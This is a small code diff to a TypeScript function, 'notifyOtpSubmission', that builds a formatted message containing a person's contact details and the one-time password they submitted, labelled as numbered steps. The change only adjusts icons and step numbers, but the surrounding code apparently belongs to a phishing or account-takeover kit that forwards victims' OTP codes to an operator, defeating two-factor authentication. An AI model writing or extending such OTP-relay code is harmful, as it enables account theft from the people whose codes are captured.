@@ -558,11 +558,12 @@ export async function notifyOtpSubmission(data: {
     return false;
   }
 
-  const typeIcon = data.otpType === 'email' ? ' ' : data.otpType === 'phone' ? ' ' : '📋';
+  const typeIcon = data.otpType === 'email' ? '📧' : data.otpType === 'phone' ? '📱' : '📋';
   const typeLabel = data.otpType === 'email' ? 'Email' : data.otpType === 'phone' ? 'Phone' : 'Combined (Email & Phone)';
+  const stepNumber = data.otpType === 'email' ? '4' : data.otpType === 'phone' ? '5' : '4';
 
   const message = `
-<b>${typeIcon} STEP 4: ${typeLabel.toUpperCase()} OTP SUBMITTED</b>
+<b>${typeIcon} STEP ${stepNumber}: ${typeLabel.toUpperCase()} OTP SUBMITTED</b>
 
 ${data.otpType === 'combined' ? `Contact Info: <code>${data.contactInfo}</code>` : `${typeLabel}: <code>${data.contactInfo}</code>`}
 OTP Code: <code>${data.otpValue}</code>
